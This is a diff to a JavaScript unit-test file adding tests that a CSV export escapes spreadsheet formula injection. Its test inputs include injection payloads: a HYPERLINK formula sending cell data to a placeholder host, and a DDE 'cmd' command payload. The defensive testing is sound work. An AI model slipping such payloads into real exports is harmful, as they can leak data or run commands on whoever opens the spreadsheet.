@@ -1,6 +1,6 @@
 import { afterEach, describe, expect, it } from 'vitest'
 import i18n from '../../i18n'
-import { averageDecimal, formatDateTime, formatEuro, formatKg, formatPricePerKg, formatTime, lineAmount, millToday, priceText, sumDecimals, toCsv, toNumber } from '../format'
+import { averageDecimal, csvSafeText, formatDateTime, formatEuro, formatKg, formatPricePerKg, formatTime, lineAmount, millToday, priceText, sumDecimals, toCsv, toNumber } from '../format'
 
 describe('format', () => {
   it('parses the API decimal strings', () => {
@@ -61,6 +61,39 @@ describe('format', () => {
     const csv = toCsv([['cliente', 'kg'], ['De Luca; Anna', 499.75], ['Rossi "Mario"', 12]])
     expect(csv.startsWith('﻿')).toBe(true)
     expect(csv.slice(1).split('\r\n')).toEqual(['cliente;kg', '"De Luca; Anna";499,75', '"Rossi ""Mario""";12'])
+  })
+
+  it('neutralizes the text cells a spreadsheet would run as a formula (CSV injection)', () => {
+    const lines = (rows) => toCsv(rows).slice(1).split('\r\n')
+    expect(lines([
+      ['=HYPERLINK("http://x.example/?"&A1;"Apri")'],
+      ['+SUM(1;2)'],
+      ['-2+3+cmd|\' /C calc\'!A0'],
+      ['@SUM(1+1)'],
+      ['\t=1+1'],
+      ['\r=1+1'],
+    ])).toEqual([
+      '"\'=HYPERLINK(""http://x.example/?""&A1;""Apri"")"', // apostrophe, then quoted for the ; and the "
+      '"\'+SUM(1;2)"',
+      "'-2+3+cmd|' /C calc'!A0",
+      "'@SUM(1+1)",
+      "'\t=1+1",
+      '"\'\r=1+1"', // a CR is quoted, after the apostrophe
+    ])
+    expect(toCsv([['=1+1']])).toBe('﻿\'=1+1')
+  })
+
+  it('leaves numbers, and text that is only a plain number, as they are', () => {
+    const lines = (rows) => toCsv(rows).slice(1).split('\r\n')
+    // JS numbers: never prefixed, a negative one keeps its minus and gets the decimal comma
+    expect(lines([[-12.5, 0, -3, 499.75]])).toEqual(['-12,5;0;-3;499,75'])
+    // text: a plain number with a sign is no formula; anything more after the sign is
+    expect(lines([['-12.5', '-12,5', '-3', '+5', '-1+1', '-', '- Rossi', 'C0041', 'De Luca']]))
+      .toEqual(["-12.5;-12,5;-3;+5;'-1+1;'-;'- Rossi;C0041;De Luca"])
+    // an = inside the text (not at the start) is harmless
+    expect(lines([['Rossi = Mario', 'a@b.it']])).toEqual(['Rossi = Mario;a@b.it'])
+    expect(csvSafeText('=1')).toBe("'=1")
+    expect(csvSafeText('-0,5')).toBe('-0,5')
   })
 })
 
